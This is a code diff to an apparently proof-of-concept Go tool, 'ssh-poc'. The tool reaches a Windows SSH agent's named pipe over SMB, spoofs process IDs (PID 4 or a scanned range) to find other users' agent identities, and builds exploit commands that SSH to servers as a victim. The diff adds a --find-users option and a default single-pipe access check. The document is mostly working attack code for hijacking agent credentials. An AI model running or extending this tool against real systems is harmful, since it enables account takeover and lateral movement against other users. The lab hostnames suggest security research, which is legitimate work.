@@ -31,6 +31,7 @@ Usage
 Examples
   ssh-poc analyze 'LAB\testuser:your-password' --host labhost.example.test
   ssh-poc analyze 'LAB\testuser:your-password' --hosts hosts.txt
+  ssh-poc analyze 'LAB\testuser:your-password' --host labhost.example.test --find-users
   ssh-poc analyze 'EXAMPLE.TEST\testuser:your-password' --host labhost.example.test \
     --auth kerberos --kdc dc.example.test
   KRB5CCNAME=FILE:/path/to/user.ccache ssh-poc analyze 'EXAMPLE.TEST\testuser' \
@@ -41,7 +42,10 @@ Examples
     --target-host sshserver.example.test --pid 4200 --ssh-user 'LAB\victim'
 
 Analysis
-  --scan-pids RANGE   Search START-END in steps of four (default 4-10000).
+  By default, open the agent pipe once using PID 4 to check remote access.
+  --find-users        Also search PIDs for accessible agent identities.
+  --scan-pids RANGE   With --find-users, search START-END in steps of four
+                      (default 4-10000).
                       User names come from accessible agent-key comments.
                       Findings appear immediately. Progress is shown every five seconds.
                       Terminal results include exploit commands using your credentials.
@@ -91,18 +95,20 @@ type request struct {
 	SSHUser, SSHHost, Command, HostKey          string
 	SSHPort                                     int
 	ScanStart, ScanEnd                          uint32
+	FindUsers                                   bool
 }
 
 type result struct {
-	Host    string           `json:"host"`
-	Auth    string           `json:"auth"`
-	Pipe    string           `json:"pipe"`
-	Stage   string           `json:"stage"`
-	Status  string           `json:"status"`
-	Error   string           `json:"error,omitempty"`
-	Users   []accessibleUser `json:"users,omitempty"`
-	Scanned uint64           `json:"scanned,omitempty"`
-	Total   uint64           `json:"total,omitempty"`
+	Host           string           `json:"host"`
+	Auth           string           `json:"auth"`
+	Pipe           string           `json:"pipe"`
+	Stage          string           `json:"stage"`
+	Status         string           `json:"status"`
+	Error          string           `json:"error,omitempty"`
+	PipeAccessible bool             `json:"pipe_accessible"`
+	Users          []accessibleUser `json:"users,omitempty"`
+	Scanned        uint64           `json:"scanned,omitempty"`
+	Total          uint64           `json:"total,omitempty"`
 }
 
 func connectAgentSession(req request, res *result, progress func(string)) (client *smb.Client, err error) {
@@ -201,15 +207,21 @@ func closeAgentSession(client *smb.Client) {
 
 func probeConnected(req request, res *result, client *smb.Client, progress func(string), scanProgress func(scanUpdate)) error {
 	res.Stage = "pipe_open"
+	client.ProcessID = 4
 	handle, err := openAgent(client)
 	if err != nil {
 		return err
 	}
+	res.PipeAccessible = true
+	progress("pipe_opened")
 	if err := client.CloseFile(handle); err != nil {
 		return err
 	}
-	progress("pipe_opened")
+	if !req.FindUsers {
+		return nil
+	}
 	res.Stage = "accessible_users"
+	progress("accessible_users")
 	res.Users, err = scanUsers(req, client, func(update scanUpdate) {
 		res.Scanned, res.Total = update.Done, update.Total
 		scanProgress(update)
@@ -257,6 +269,7 @@ func run(args []string) int {
 	options.IntVar(&req.SSHPort, "ssh-port", 22, "SSH destination port")
 	options.StringVar(&req.Command, "command", "", "run a command instead of an interactive shell")
 	options.StringVar(&req.HostKey, "host-key", "", "expected SHA256 SSH host-key fingerprint")
+	options.BoolVar(&req.FindUsers, "find-users", false, "scan PIDs for accessible agent identities")
 	scanRange := options.String("scan-pids", "4-10000", "inclusive Windows PID range")
 	timeout := options.Duration("timeout", 3*time.Minute, "timeout per target")
 	jsonOutput := options.Bool("json", false, "emit one JSON result per target")
@@ -294,16 +307,12 @@ func run(args []string) int {
 		errorln("[-] exploit requires --host, --target-host and --pid. Use terminal output.")
 		return 2
 	}
-	scanProvided := false
 	provided := make(map[string]bool)
 	options.Visit(func(option *flag.Flag) {
 		provided[option.Name] = true
-		if option.Name == "scan-pids" {
-			scanProvided = true
-		}
 	})
-	if exploit && scanProvided {
-		errorln("[-] --scan-pids is for analyze. Exploit uses only --pid.")
+	if err := configureAnalysis(&req, exploit, *scanRange, provided); err != nil {
+		errorf("[-] %v\n", err)
 		return 2
 	}
 	account, password, _ := strings.Cut(credential, ":")
@@ -354,12 +363,6 @@ func run(args []string) int {
 			return 1
 		}
 		return 0
-	}
-	var rangeErr error
-	req.ScanStart, req.ScanEnd, rangeErr = parsePIDRange(*scanRange)
-	if rangeErr != nil {
-		errorf("[-] %v\n", rangeErr)
-		return 2
 	}
 	hosts := []string{req.Host}
 	if *hostFile != "" {
@@ -459,6 +462,9 @@ func runTarget(executable string, req request, timeout time.Duration, progress b
 		if err = decoder.Decode(&event); err != nil {
 			break
 		}
+		if event.Progress == "pipe_opened" {
+			res.PipeAccessible = true
+		}
 		if event.Progress != "" && progress {
 			printProgress(event.Progress)
 		}
@@ -505,7 +511,7 @@ func runTarget(executable string, req request, timeout time.Duration, progress b
 
 func printResult(res result) {
 	if res.Status == "opened" {
-		if len(res.Users) == 0 {
+		if res.Stage == "accessible_users" && len(res.Users) == 0 {
 			statusln("[-] No accessible agent users found")
 		}
 		return
